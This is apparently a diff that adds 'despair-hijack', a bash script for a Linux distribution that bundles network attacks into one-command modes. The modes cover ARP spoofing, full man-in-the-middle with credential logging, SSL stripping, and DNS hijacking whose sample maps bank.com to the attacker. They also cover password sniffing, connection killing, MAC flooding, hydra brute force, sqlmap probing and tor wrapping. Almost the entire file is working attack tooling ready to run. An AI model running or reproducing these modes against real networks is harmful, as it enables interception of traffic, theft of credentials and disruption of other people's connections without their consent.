@@ -1,0 +1,353 @@
+#!/bin/bash
+# despair-hijack - Despair Linux network hijack toolbox
+# wraps bettercap / mitmproxy / dsniff into one-command modes
+set -u
+
+# only emit ANSI when the terminal can take it (the Linux console tty0 cannot)
+_NCOL=$(tput colors 2>/dev/null || echo 0)
+if [ -t 1 ] && [ "${_NCOL:-0}" -ge 8 ] 2>/dev/null; then
+    C_RED=$(printf "\033[31m"); C_GRN=$(printf "\033[32m"); C_YEL=$(printf "\033[33m")
+    C_CYN=$(printf "\033[36m"); C_BLD=$(printf "\033[1m");  C_RST=$(printf "\033[0m")
+else
+    C_RED=""; C_GRN=""; C_YEL=""; C_CYN=""; C_BLD=""; C_RST=""
+fi
+IFACE=""
+LOG=/var/log/despair-hijack.log
+
+need_root() {
+  if [ "$(id -u)" -ne 0 ]; then
+    echo "${C_RED}this tool needs root${C_RST}"
+    exit 1
+  fi
+}
+
+log() {
+  echo "$(date '+%F %T') $*" >> "$LOG" 2>/dev/null
+}
+
+pick_iface() {
+  if [ -z "$IFACE" ]; then
+    IFACE=$(ip -o route show default 2>/dev/null | awk '{print $5; exit}')
+  fi
+  if [ -z "$IFACE" ]; then
+    echo "${C_RED}no default route interface, use -i <iface>${C_RST}" >&2
+    exit 1
+  fi
+  echo "$IFACE"
+}
+
+gw_ip() {
+  ip -o route show default | awk '{print $3; exit}'
+}
+
+usage() {
+  echo "${C_CYN}${C_BLD}DESPAIR LINUX - NETWORK HIJACK TOOLBOX${C_RST}"
+  echo ""
+  echo "USAGE: hijack <mode> [-i iface] [-t target] [arg]"
+  echo ""
+  echo "MODES"
+  echo "  scan             passive host discovery on the LAN (bettercap net.probe)"
+  echo "  mitm             full MITM: ARP spoof + sniff + URL logging, all targets"
+  echo "  arp <ip|all>     ARP spoof one target (default: gateway)"
+  echo "  sslstrip         SSL strip + HTTPS proxy hijack"
+  echo "  dns <hostsfile>  DNS hijack: resolve everything to your IP"
+  echo "  proxy [port]     mitmproxy transparent proxy (default 8080)"
+  echo "  dump [secs]      plaintext password sniff with dsniff"
+  echo "  sniff [filter]   tcpdump capture"
+  echo "  kill <ip>        cut every connection of a target (tcpkill)"
+  echo "  flood [secs]     MAC flood the switch (macof)"
+  echo "  port [target]    fast TCP port scan (nmap top 1000 + service detect)"
+  echo "  vuln [target]    nmap NSE vuln scripts against a host"
+  echo "  web [url]        web fingerprint + nikto scan (whatweb + nikto)"
+  echo "  dir [url]        directory brute force (gobuster + dirsearch)"
+  echo "  sql [url]        sqlmap injection probe (safe: --batch --level 2)"
+  echo "  brute <target>   credential attack (hydra / ncrack; env SERVICE USERLIST WORDLIST)"
+  echo "  recon <domain>   dns + whois + subdomain recon"
+  echo "  tor              check tor/proxychains/torsocks/openvpn availability"
+  echo "  wifi             wireless audit hints (hostapd + airodump)"
+  echo "  status           show current hijack state"
+  echo ""
+  echo "OPTIONS"
+  echo "  -i <iface>       network interface (auto-detected by default)"
+  echo "  -t <target>      target IP"
+  echo ""
+  echo "EXAMPLES"
+  echo "  hijack scan"
+  echo "  hijack mitm"
+  echo "  hijack arp 192.168.1.100"
+  echo "  hijack dns /etc/hijack.hosts"
+  echo "  hijack dump 60"
+  echo "  hijack proxy 8080"
+}
+
+MODE="${1:-}"
+shift || true
+
+# -h / --help / help 都要直接出帮助，别掉到 unknown mode 里
+case "$MODE" in
+  -h|--help|help|-help) usage; exit 0 ;;
+esac
+[ -z "$MODE" ] && { usage; exit 1; }
+
+TARGET=""
+while getopts "i:t:h" opt 2>/dev/null; do
+  case "$opt" in
+    i) IFACE="$OPTARG" ;;
+    t) TARGET="$OPTARG" ;;
+    h) usage; exit 0 ;;
+    *) usage; exit 1 ;;
+  esac
+done
+shift $((OPTIND-1)) 2>/dev/null || true
+[ -z "$TARGET" ] && TARGET="${1:-}"
+
+case "$MODE" in
+scan)
+  need_root
+  IF=$(pick_iface)
+  echo "${C_GRN}[*] passive discovery on $IF for 45s${C_RST}"
+  timeout 45 bettercap -iface "$IF" -eval 'net.probe on; ticker on' 2>&1 | tail -60
+  echo "${C_GRN}[*] done${C_RST}"
+  ;;
+
+arp)
+  need_root
+  IF=$(pick_iface)
+  GW=$(gw_ip)
+  T=${TARGET:-$GW}
+  echo "${C_GRN}[*] ARP spoof target=$T gateway=$GW iface=$IF${C_RST}"
+  echo "${C_YEL}    Ctrl+C to stop, ARP restore is automatic${C_RST}"
+  bettercap -iface "$IF" -eval "set arp.spoof.targets $T; arp.spoof on; net.sniff on" 2>&1 | tail -60
+  ;;
+
+mitm)
+  need_root
+  IF=$(pick_iface)
+  echo "${C_GRN}[*] full MITM on $IF gateway=$(gw_ip)${C_RST}"
+  echo "${C_YEL}    captured URLs and creds go to $LOG${C_RST}"
+  bettercap -iface "$IF" -eval 'set arp.spoof.fullduplex true; arp.spoof on; net.sniff on; events.stream on' 2>&1 | tee -a "$LOG"
+  ;;
+
+sslstrip)
+  need_root
+  IF=$(pick_iface)
+  echo "${C_GRN}[*] SSL strip + HTTPS proxy hijack on $IF${C_RST}"
+  echo "${C_YEL}    victim browsers fall back to http, credentials exposed${C_RST}"
+  bettercap -iface "$IF" -eval 'set arp.spoof.fullduplex true; arp.spoof on; set https.proxy.sslstrip true; https.proxy on; net.sniff on' 2>&1 | tee -a "$LOG"
+  ;;
+
+dns)
+  need_root
+  IF=$(pick_iface)
+  HF=$TARGET
+  if [ -z "$HF" ] || [ ! -f "$HF" ]; then
+    echo "${C_RED}need a hosts file: hijack dns <file>${C_RST}"
+    echo ""
+    echo "example /etc/hijack.hosts:"
+    echo "  *.example.com  10.0.0.1"
+    echo "  bank.com       10.0.0.1"
+    exit 1
+  fi
+  echo "${C_GRN}[*] DNS hijack via $HF on $IF${C_RST}"
+  bettercap -iface "$IF" -eval "set dns.spoof.all true; set dns.spoof.hosts $HF; dns.spoof on; arp.spoof on" 2>&1 | tee -a "$LOG"
+  ;;
+
+proxy)
+  need_root
+  PORT=$TARGET
+  [ -z "$PORT" ] && PORT=8080
+  echo "${C_GRN}[*] mitmproxy transparent proxy on port $PORT${C_RST}"
+  # ★ 用 mitmdump 而不是 mitmproxy：mitmproxy 是 curses 交互界面，没有 tty 直接退出
+  #   （Error: mitmproxy's console interface requires a tty）
+  #   mitmdump 是同一引擎的无界面版本，适合脚本 / systemd / 非交互调用
+  if command -v mitmdump >/dev/null 2>&1; then
+    mitmdump --mode transparent --listen-port "$PORT" --set block_global=false 2>&1 | tee -a "$LOG"
+  else
+    echo "${C_RED}mitmdump not found${C_RST}"; exit 1
+  fi
+  ;;
+
+dump)
+  need_root
+  IF=$(pick_iface)
+  SECS=$TARGET
+  [ -z "$SECS" ] && SECS=30
+  echo "${C_GRN}[*] plaintext credential sniff for ${SECS}s on $IF${C_RST}"
+  timeout "$SECS" dsniff -i "$IF" 2>&1 | tee -a "$LOG"
+  echo "${C_GRN}[*] done${C_RST}"
+  ;;
+
+sniff)
+  need_root
+  IF=$(pick_iface)
+  echo "${C_GRN}[*] tcpdump on $IF filter=${TARGET:-any}${C_RST}"
+  # tcpdump 默认 -Z tcpdump；如果安装时 %pre 的 useradd 没跑（tsflags=noscripts），
+  # 它会报 Couldn't find user 'tcpdump' 直接退出，所以这里显式探测一次
+  TD_OPT=""
+  if ! getent passwd tcpdump >/dev/null 2>&1; then TD_OPT="-Z root"; fi
+  tcpdump $TD_OPT -i "$IF" -nn -A $TARGET
+  ;;
+
+kill)
+  need_root
+  IF=$(pick_iface)
+  T=$TARGET
+  if [ -z "$T" ]; then echo "${C_RED}hijack kill <ip>${C_RST}"; exit 1; fi
+  echo "${C_RED}[!] cutting all connections of $T (Ctrl+C to stop)${C_RST}"
+  tcpkill -i "$IF" -9 host "$T"
+  ;;
+
+flood)
+  need_root
+  IF=$(pick_iface)
+  SECS=$TARGET
+  [ -z "$SECS" ] && SECS=10
+  echo "${C_RED}[!] MAC flood ${SECS}s on $IF - this will hurt the switch${C_RST}"
+  timeout "$SECS" macof -i "$IF"
+  echo "${C_GRN}[*] stopped, the switch CAM table recovers by itself${C_RST}"
+  ;;
+
+wifi)
+  need_root
+  IF=$(pick_iface)
+  echo "${C_GRN}[*] wireless audit${C_RST}"
+  echo "  1) hotspot: hostapd /etc/hostapd/hostapd.conf"
+  echo "  2) dhcp:    dnsmasq -C /etc/dnsmasq-hotspot.conf"
+  echo "  3) capture: airodump-ng $IF"
+  echo "  4) then:    hijack mitm"
+  ;;
+
+# ---- offensive modes: nmap / nikto / sqlmap / hydra / gobuster ----
+port)
+  need_root
+  T="${TARGET:-}"
+  [ -z "$T" ] && { echo "${C_RED}usage: hijack port <ip|host>${C_RST}"; exit 1; }
+  echo "${C_GRN}[*] nmap fast scan on $T${C_RST}"
+  nmap -T4 -sS -sV --top-ports 1000 "$T" 2>&1 | tee -a "$LOG"
+  ;;
+
+vuln)
+  need_root
+  T="${TARGET:-}"
+  [ -z "$T" ] && { echo "${C_RED}usage: hijack vuln <ip|host>${C_RST}"; exit 1; }
+  echo "${C_RED}[!] nmap vuln scripts on $T - this is noisy${C_RST}"
+  nmap -T4 -sV --script vuln "$T" 2>&1 | tee -a "$LOG"
+  ;;
+
+web)
+  need_root
+  U="${TARGET:-http://127.0.0.1}"
+  echo "${C_GRN}[*] web fingerprint of $U${C_RST}"
+  command -v whatweb >/dev/null 2>&1 && whatweb -a 3 "$U" 2>&1 | tee -a "$LOG"
+  echo ""
+  echo "${C_GRN}[*] nikto scan of $U${C_RST}"
+  if command -v nikto >/dev/null 2>&1; then
+    timeout 300 nikto -h "$U" -nointeractive 2>&1 | tail -60 | tee -a "$LOG"
+  else
+    echo "${C_RED}nikto not found${C_RST}"
+  fi
+  ;;
+
+dir)
+  need_root
+  U="${TARGET:-http://127.0.0.1}"
+  WL=""
+  for c in /usr/share/gobuster/directory-list-2.3-small.txt /usr/share/wordlists/dirb/common.txt /opt/pentest/nikto/databases/db_dictionary; do
+    [ -f "$c" ] && { WL="$c"; break; }
+  done
+  echo "${C_GRN}[*] directory brute force on $U (wordlist=${WL:-none})${C_RST}"
+  if [ -n "$WL" ] && command -v gobuster >/dev/null 2>&1; then
+    gobuster dir -u "$U" -w "$WL" -t 30 --timeout 10s 2>&1 | tee -a "$LOG"
+  elif command -v dirsearch >/dev/null 2>&1; then
+    dirsearch -u "$U" 2>&1 | tail -40 | tee -a "$LOG"
+  else
+    echo "${C_RED}need gobuster or dirsearch${C_RST}"; exit 1
+  fi
+  ;;
+
+sql)
+  need_root
+  U="${TARGET:-}"
+  [ -z "$U" ] && { echo "${C_RED}usage: hijack sql <url>${C_RST}"; exit 1; }
+  if command -v sqlmap >/dev/null 2>&1; then
+    echo "${C_GRN}[*] sqlmap probe on $U${C_RST}"
+    sqlmap -u "$U" --batch --level 2 --risk 1 --threads 4 2>&1 | tail -80 | tee -a "$LOG"
+  else
+    echo "${C_RED}sqlmap not found (pip install / /opt/pentest/sqlmap)${C_RST}"; exit 1
+  fi
+  ;;
+
+brute)
+  need_root
+  T="${TARGET:-}"
+  SVC="${SERVICE:-ssh}"
+  USR="${USERLIST:-root}"
+  WL="${WORDLIST:-/usr/share/wordlists/rockyou.txt}"
+  [ -z "$T" ] && { echo "${C_RED}usage: hijack brute <target>  (SERVICE=ssh USERLIST=root WORDLIST=/path)${C_RST}"; exit 1; }
+  echo "${C_RED}[!] credential attack target=$T service=$SVC user=$USR${C_RST}"
+  if command -v hydra >/dev/null 2>&1; then
+    hydra -l "$USR" -P "$WL" -t 4 -f "$T" "$SVC" 2>&1 | tail -40 | tee -a "$LOG"
+  elif command -v ncrack >/dev/null 2>&1; then
+    ncrack -u "$USR" -P "$WL" "$T:$SVC" 2>&1 | tail -40 | tee -a "$LOG"
+  else
+    echo "${C_RED}neither hydra nor ncrack found${C_RST}"; exit 1
+  fi
+  ;;
+
+recon)
+  need_root
+  D="${TARGET:-}"
+  [ -z "$D" ] && { echo "${C_RED}usage: hijack recon <domain>${C_RST}"; exit 1; }
+  echo "${C_GRN}[*] dns recon for $D${C_RST}"
+  for t in A MX NS TXT; do
+    echo "${C_CYN}-- $t --${C_RST}"
+    dig +short "$D" "$t" 2>/dev/null | head -10
+  done
+  echo "${C_CYN}-- whois --${C_RST}"
+  if command -v whois >/dev/null 2>&1; then whois "$D" 2>/dev/null | head -25; else echo "  whois not installed"; fi
+  echo "${C_CYN}-- common subdomains --${C_RST}"
+  for s in www mail ftp admin api dev test vpn; do
+    ip=$(getent hosts "$s.$D" 2>/dev/null | awk '{print $1; exit}')
+    [ -n "$ip" ] && echo "  $s.$D -> $ip"
+  done
+  ;;
+
+tor)
+  echo "${C_GRN}[*] anonymity helpers${C_RST}"
+  for b in tor torsocks proxychains4 openvpn; do
+    if command -v "$b" >/dev/null 2>&1; then
+      echo "  OK   $b -> $(command -v "$b")"
+    else
+      echo "  MISS $b"
+    fi
+  done
+  echo ""
+  echo "  start tor    : systemctl start tor"
+  echo "  wrap a shell : torsocks bash"
+  echo "  proxy chain  : proxychains4 curl ifconfig.me"
+  ;;
+status)
+  echo "${C_BLD}== hijack status ==${C_RST}"
+  echo "  iface: $(pick_iface 2>/dev/null)"
+  echo "  gateway: $(gw_ip 2>/dev/null)"
+  echo ""
+  echo "${C_BLD}-- processes --${C_RST}"
+  ps -eo pid,comm,args 2>/dev/null | grep -E 'bettercap|mitmproxy|dsniff|arpspoof|tcpdump' | grep -v grep || echo "  none"
+  echo ""
+  echo "${C_BLD}-- arp table --${C_RST}"
+  ip neigh show 2>/dev/null | head -20
+  echo ""
+  echo "${C_BLD}-- log tail --${C_RST}"
+  tail -10 "$LOG" 2>/dev/null || echo "  empty"
+  ;;
+
+"")
+  usage
+  ;;
+
+*)
+  echo "${C_RED}unknown mode: $MODE${C_RST}"
+  usage
+  exit 1
+  ;;
+esac
